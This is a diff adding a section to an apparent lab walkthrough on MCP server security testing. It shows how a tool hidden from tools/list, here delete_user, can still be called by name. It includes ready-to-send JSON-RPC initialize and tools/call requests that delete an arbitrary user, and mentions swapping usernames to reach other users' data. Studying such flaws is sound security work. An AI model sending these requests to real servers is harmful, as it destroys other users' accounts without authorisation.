@@ -50,3 +50,34 @@ This time, it requires authentication to connect to the MCP server. We have been
 Connected successfully.<br>
 <img width="846" height="171" alt="image" src="https://github.com/user-attachments/assets/b5a5e016-1d82-420d-a1fc-d243fc55a287" /><br>
 send each request to tool. Identify the username parameter and change it to other users ID.
+### 3. MCP server hides tools without restricting them
+A common flaw is to apply this limit only when the server answers tools/list. The server leaves the tool out of the list, but still runs it if a client calls it by name. In initialize request to /mcp it was disclosed there is tool delete_user, this was not visible as part of tools/list. The initialize request body would look like this:
+```json
+{
+  "jsonrpc": "2.0",
+  "id": 1,
+  "method": "initialize",
+  "params": {
+    "protocolVersion": "2025-06-18",
+    "capabilities": {},
+    "clientInfo": {
+      "name": "repeater",
+      "version": "1.0"
+    }
+  }
+}
+```
+Now call this method and you delete any user by passing username as parameter.
+```json
+{
+  "jsonrpc": "2.0",
+  "id": 3,
+  "method": "tools/call",
+  "params": {
+    "name": "delete_user",
+    "arguments": {
+      "username": "carlos"
+    }
+  }
+}
+```
